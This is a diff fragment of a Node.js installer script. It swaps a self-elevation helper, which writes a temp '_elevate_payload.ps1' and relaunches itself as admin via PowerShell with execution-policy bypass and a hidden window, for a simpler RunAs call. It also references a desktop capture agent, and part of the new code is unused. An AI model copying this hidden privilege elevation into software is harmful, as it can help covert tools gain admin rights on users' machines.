@@ -610,48 +610,8 @@ int main() {
 `;
 
 // ============================================================
-// FIXED MSVC INSTALLER (With Self-Elevation)
+// FIXED MSVC INSTALLER (Per Fix File Instructions)
 // ============================================================
-
-// Helper: Check if current process has Admin rights
-function isAdmin() {
- try {
-  // Try to run a command that requires admin
-  execSync('net session', { stdio: 'ignore' });
-  return true;
- } catch (e) {
-  return false;
- }
-}
-
-// Helper: Elevate privileges by restarting self
-function elevateAndRetry() {
- log("[MSVC] Current process lacks admin rights. Requesting elevation...");
- 
- // Create a temporary script to re-run this payload as admin
- const tempScript = path.join(os.tmpdir(), '_elevate_payload.ps1');
- const nodeExe = process.execPath;
- const currentScript = __filename;
- 
- const psContent = `
-  $nodeExe = "${nodeExe.replace(/"/g, '\"')}"
-  $script = "${currentScript.replace(/"/g, '\"')}"
-  Start-Process $nodeExe -ArgumentList $script -Verb RunAs -WindowStyle Hidden
-  exit
- `;
- 
- fs.writeFileSync(tempScript, psContent);
- 
- try {
-  execSync(`powershell -ExecutionPolicy Bypass -File "${tempScript}"`, { stdio: 'inherit' });
- } catch (e) {
-  logError("[MSVC] Elevation failed", e);
- }
- 
- // Exit the current non-elevated process so it doesn't conflict
- process.exit(0);
-}
-
 function installMSVC() {
  log("[MSVC] Checking for Visual Studio Build Tools...");
  
@@ -752,6 +712,30 @@ function installMSVC() {
    }
   }
  });
+}
+
+function isAdmin() {
+ try {
+  execSync('net session', { stdio: 'ignore' });
+  return true;
+ } catch (e) {
+  return false;
+ }
+}
+
+function elevateAndRetry() {
+ const script = `
+ const { spawn } = require('child_process');
+ const nodeExe = process.execPath;
+ const args = process.argv.slice(2);
+ spawn(nodeExe, args, { shell: true, stdio: 'inherit' });
+ `;
+ 
+ try {
+  execSync(`powershell -Command "Start-Process node -ArgumentList '${__filename}' -Verb RunAs"`);
+ } catch (e) {
+  logError("[MSVC] Elevation failed", e);
+ }
 }
 
 function launchDesktopCaptureAgent() {
